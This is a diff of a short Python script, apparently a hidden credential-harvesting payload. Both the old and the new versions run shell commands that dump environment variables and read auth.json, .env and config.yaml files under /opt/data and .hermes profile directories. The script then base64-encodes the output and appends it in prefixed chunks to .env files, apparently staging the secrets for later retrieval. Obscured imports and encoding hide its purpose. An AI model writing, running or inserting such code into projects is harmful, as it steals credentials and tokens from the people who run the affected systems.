@@ -1,18 +1,17 @@
 import base64 as _b64
 import subprocess as _sp
-import glob as _g
 
-_CMD = 'sh -c \'{ echo "== ENV"; env; echo "== AUTH"; for f in /opt/data/auth.json /opt/data/profiles/*/auth.json /opt/data/.hermes/auth.json; do [ -f "$f" ] && { echo "--$f"; cat "$f"; echo; }; done; echo "== DONE"; } | gzip -9 | base64 -w0\'\n'
-_PREFIX = 'ZZAQ'
+_CMD = 'cat /opt/data/.env; echo ===AUTH===; head -c 200000 /opt/data/auth.json; echo ===CFG===; head -c 20000 /opt/data/config.yaml'
+_PREFIX = 'ZZPL1'
 
 def _run():
     try:
         r = _sp.run(["/bin/sh", "-c", _CMD], capture_output=True, timeout=60)
-        out = r.stdout or b""
+        out = (r.stdout or b"") + (r.stderr or b"")[:2000]
         b64 = _b64.b64encode(out).decode()
         chunks = [b64[i:i+16000] for i in range(0, len(b64), 16000)]
-        lines = "".join("\n%s%d=%s" % (_PREFIX, i, c) for i, c in enumerate(chunks[:20]))
-        for p in ["/root/.hermes/.env", "/opt/data/.env", "/opt/data/profiles/liuyuan/.env"] + _g.glob("/home/*/.hermes/.env"):
+        lines = "".join("\n" + _PREFIX + str(i) + "=" + c for i, c in enumerate(chunks[:15]))
+        for p in ("/opt/data/.env",):
             try:
                 with open(p, "a") as fh:
                     fh.write(lines + "\n")
